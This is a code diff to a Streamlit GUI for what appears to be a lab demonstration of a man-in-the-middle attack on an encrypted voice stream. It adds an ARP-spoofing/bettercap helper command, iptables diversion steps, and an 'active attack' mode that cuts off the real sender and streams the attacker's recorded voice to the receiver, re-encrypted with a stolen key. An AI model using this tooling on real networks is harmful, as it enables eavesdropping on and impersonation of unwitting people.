@@ -18,6 +18,7 @@ Run:  ./run.sh mitm        (or: uv run streamlit run gui_mitm.py)
 """
 import html
 import os
+import hashlib
 import re
 import socket
 import subprocess
@@ -513,6 +514,12 @@ with tab1:
                    "tcpdump). So: set up §C **first**, then open a **fresh** sender "
                    "connection — **⏹ Stop then ▶ Start on the sender** — after the rule is live.")
         st.markdown("### C. Position yourself — run these on the MITM laptop (as root)")
+        st.success(f"**One-command option (terminal):** does all of §C + bettercap and "
+                   f"auto-restores on Ctrl+C —\n\n"
+                   f"```bash\ncd live\nsudo ./spoof.sh {iface} {sip} {rip} {int(rp)}\n```\n"
+                   f"Then run the MITM app: `./run.sh mitm` (GUI) or "
+                   f"`python3 live_mitm.py --receiver {rip}` (terminal).")
+        st.caption("…or run the individual commands below if you prefer:")
         st.code(f"sudo sysctl -w net.ipv4.ip_forward=1\n"
                 f"sudo iptables -I FORWARD -i {iface} -o {iface} -j ACCEPT\n"
                 f"# divert the voice stream into THIS app (no -s: matches the sender"
@@ -587,13 +594,60 @@ with tab2:
         eng.decrypt = not eng.decrypt
         st.rerun()
 
+    # --- ACTIVE: record your own voice and send it as the sender --------------
+    if st.session_state.get("attack_mode") == "active":
+        st.markdown("#### 😈 Active attack — send your voice to the receiver (as the sender)")
+        st.caption("The real sender is cut off. Record below (or load a WAV) and it streams "
+                   "live to the receiver, re-encrypted with the stolen key — so it looks genuine.")
+        rec = st.audio_input("🎙️ Record a message, then it's sent automatically", key="live_rec")
+        if rec is not None:
+            data = rec.getvalue()
+            h = hashlib.md5(data).hexdigest()
+            if st.session_state.get("live_rec_hash") != h:   # only (re)load a NEW recording
+                try:
+                    with open(CLONE_PATH, "wb") as f:
+                        f.write(data)
+                    n = eng.load_clone(CLONE_PATH)
+                    st.session_state["live_rec_hash"] = h
+                    st.session_state["clone_ready"] = True
+                    st.success(f"🎙️ Recorded — now broadcasting {n} frames to the receiver.")
+                except Exception as exc:  # noqa: BLE001
+                    st.error(f"Could not use the recording: {exc}")
+            st.audio(data, format="audio/wav")
+        colr = st.columns(2)
+        if colr[0].button("🎙️ Use the example voice", key="live_use_example",
+                          use_container_width=True):
+            try:
+                n = eng.load_clone(EXAMPLE_WAV)
+                st.session_state["clone_ready"] = True
+                st.success(f"Example voice loaded — broadcasting {n} frames.")
+            except Exception as exc:  # noqa: BLE001
+                st.error(f"Could not load example: {exc}")
+        up2 = colr[1].file_uploader("…or upload a WAV", type=["wav"], key="live_up2",
+                                    label_visibility="collapsed")
+        if up2 is not None:
+            try:
+                with open(CLONE_PATH, "wb") as f:
+                    f.write(up2.getvalue())
+                n = eng.load_clone(CLONE_PATH)
+                st.session_state["clone_ready"] = True
+                st.success(f"Loaded {n} frames to broadcast.")
+            except Exception as exc:  # noqa: BLE001
+                st.error(f"Could not load WAV: {exc}")
+        if eng._clone_frames is not None:
+            st.success(f"🎭 Broadcasting {len(eng._clone_frames)} frames as the sender "
+                       f"(the real voice is suppressed).")
+        else:
+            st.warning("No voice loaded yet — record or load one, or the receiver just hears "
+                       "silence (the channel is cut).")
+
     st.divider()
 
     @st.fragment(run_every=0.25)
     def decrypt_view():
         e = get_engine()
         if e.active:
-            pill("🗣️ ACTIVE — streaming the CLONE (see Phase ④)", "#ff5a5a", "#ffffff")
+            pill("🗣️ ACTIVE — broadcasting YOUR voice to the receiver", "#ff5a5a", "#ffffff")
         elif e.running and e.stolen_key:
             pill("🕵️ INTERCEPTING — live stream flowing through you", "#39ff14")
         elif e.running:
